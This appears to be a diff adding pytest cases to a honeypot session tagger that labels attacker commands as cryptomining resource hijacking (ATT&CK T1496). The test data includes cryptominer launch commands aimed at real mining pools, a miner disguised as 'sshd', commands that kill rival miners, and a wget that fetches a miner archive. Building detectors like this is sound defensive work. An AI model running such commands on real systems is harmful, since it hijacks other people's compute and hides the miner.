@@ -314,3 +314,35 @@ def test_disable_firewall(line):
 @pytest.mark.parametrize("line", ["iptables -L", "ufw status", "systemctl status firewalld"])
 def test_not_disable_firewall(line):
     assert "T1562.004" not in tags(make_session([line]))
+
+
+# --- T1496 resource hijacking ------------------------------------------------------------
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        "./xmrig -o pool.supportxmr.com:443 -u 4ABC -k --tls",
+        "nohup ./.x/minerd -a cryptonight -o stratum+tcp://203.0.113.9:3333 &",
+        "pkill -9 xmrig; killall -9 kdevtmpfsi minerd",
+        "wget http://198.51.100.20/xmrig-6.21.0-linux-static-x64.tar.gz",
+        "./sshd -o gulf.moneroocean.stream:10128 -u 4ABC",
+    ],
+)
+def test_resource_hijacking(line):
+    assert tags(make_session([line]))["T1496"] == [line]
+
+
+@pytest.mark.parametrize("line", ["top", "ps aux | grep -v grep", "./x86", "uname -m"])
+def test_not_resource_hijacking(line):
+    assert "T1496" not in tags(make_session([line]))
+
+
+def test_miner_download_record_is_evidence():
+    from helpers import T0
+
+    from honeylab.sessions import Download
+
+    s = make_session()
+    s.downloads = [Download(T0, "http://198.51.100.20/XMRig.tar.gz", "ab" * 32)]
+    assert tags(s)["T1496"] == ["http://198.51.100.20/XMRig.tar.gz"]
